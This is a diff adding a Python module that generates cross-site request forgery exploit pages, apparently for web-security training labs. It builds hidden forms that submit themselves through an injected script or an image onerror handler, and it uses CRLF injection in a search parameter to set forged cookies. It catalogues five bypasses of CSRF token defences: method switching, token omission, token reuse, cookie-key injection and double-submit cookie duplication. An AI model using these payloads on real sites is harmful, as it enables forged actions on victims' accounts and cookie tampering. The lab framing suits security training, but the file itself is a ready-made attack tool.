@@ -1,0 +1,84 @@
+from __future__ import annotations
+
+from dataclasses import dataclass
+from typing import Callable
+
+_AUTO = "<script>document.forms[0].submit();</script>"
+_IMG = '<img src="{src}" onerror="document.forms[0].submit();">'
+_INJECT = "{lab}/?search=test%0d%0aSet-Cookie:%20{name}={value}%3b%20SameSite=None"
+
+
+@dataclass
+class Ctx:
+    lab: str
+    action: str
+    fields: dict[str, str]
+    token_name: str = "csrf"
+    token_value: str | None = None
+    cookie_name: str = "csrfKey"
+    cookie_value: str | None = None
+
+
+@dataclass
+class Form:
+    lab: str
+    action: str
+    fields: dict[str, str]
+    method: str = "POST"
+    token_name: str = "csrf"
+    token_value: str | None = None
+    inject_name: str | None = None
+    inject_value: str | None = None
+
+    def html(self) -> str:
+        inputs = [f'<input type="hidden" name="{n}" value="{v}">' for n, v in self.fields.items()]
+        if self.token_value is not None:
+            inputs.append(f'<input type="hidden" name="{self.token_name}" value="{self.token_value}">')
+        form = f'<form method="{self.method}" action="{self.lab}{self.action}">' + "".join(inputs) + "</form>"
+        if self.inject_name is not None:
+            src = _INJECT.format(lab=self.lab, name=self.inject_name, value=self.inject_value)
+            return form + _IMG.format(src=src)
+        return form + _AUTO
+
+
+@dataclass
+class Bypass:
+    name: str
+    build: Callable[[Ctx], Form]
+    needs_token: bool = False
+    needs_cookie: bool = False
+
+
+def _form(c: Ctx, **kw) -> Form:
+    return Form(c.lab, c.action, c.fields, token_name=c.token_name, **kw)
+
+
+def _method(c: Ctx) -> Form:
+    return _form(c, method="GET")
+
+
+def _missing(c: Ctx) -> Form:
+    return _form(c)
+
+
+def _reuse(c: Ctx) -> Form:
+    return _form(c, token_value=c.token_value)
+
+
+def _cookie_key(c: Ctx) -> Form:
+    return _form(c, token_value=c.token_value, inject_name=c.cookie_name, inject_value=c.cookie_value)
+
+
+def _cookie_dup(c: Ctx) -> Form:
+    return _form(c, token_value="fake", inject_name=c.token_name, inject_value="fake")
+
+
+ALL = [
+    Bypass("method", _method),
+    Bypass("missing", _missing),
+    Bypass("reuse", _reuse, needs_token=True),
+    Bypass("cookie-key", _cookie_key, needs_token=True, needs_cookie=True),
+    Bypass("cookie-dup", _cookie_dup),
+]
+
+BY_NAME = {b.name: b for b in ALL}
